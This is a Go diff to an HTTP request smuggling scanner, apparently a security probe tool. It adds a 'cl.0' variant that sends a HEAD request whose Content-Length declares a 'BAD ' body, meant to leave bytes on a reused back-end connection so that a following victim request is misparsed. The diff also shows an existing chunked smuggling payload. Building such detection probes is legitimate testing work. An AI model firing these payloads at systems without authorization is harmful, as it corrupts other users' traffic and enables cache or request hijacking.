@@ -32,6 +32,11 @@ const (
 	// VariantH2Downgrade writes HTTP/1.1 bytes on a connection that negotiated
 	// h2, to catch front-ends that downgrade instead of rejecting.
 	VariantH2Downgrade SmuggleVariant = "h2.downgrade"
+	// VariantCL0 sends a HEAD carrier whose Content-Length declares a body. A
+	// front-end that forwards the declared body to a back-end that treats HEAD
+	// as bodyless leaves those bytes on the reused back-end connection, so the
+	// next client's victim request is parsed with the leftover prefix.
+	VariantCL0 SmuggleVariant = "cl.0"
 )
 
 // SmugglingProbe sends one framing-disagreement payload followed by a victim
@@ -424,6 +429,19 @@ func (p *SmugglingProbe) build(variant SmuggleVariant, target Target, canaryPath
 				{Key: "Connection", Value: "keep-alive"},
 			},
 			Body: []byte("0\r\n\r\nG"),
+		})
+	case VariantCL0:
+		body := []byte("BAD ")
+		return render(requestSpec{
+			Method: "HEAD",
+			Path:   target.RequestPath(),
+			Headers: []rawhttp.Header{
+				{Key: "Host", Value: host},
+				{Key: "User-Agent", Value: "omnislash-probe/1"},
+				{Key: "Content-Length", Value: strconv.Itoa(len(body))},
+				{Key: "Connection", Value: "keep-alive"},
+			},
+			Body: body,
 		})
 	case VariantH2Downgrade:
 		return render(requestSpec{
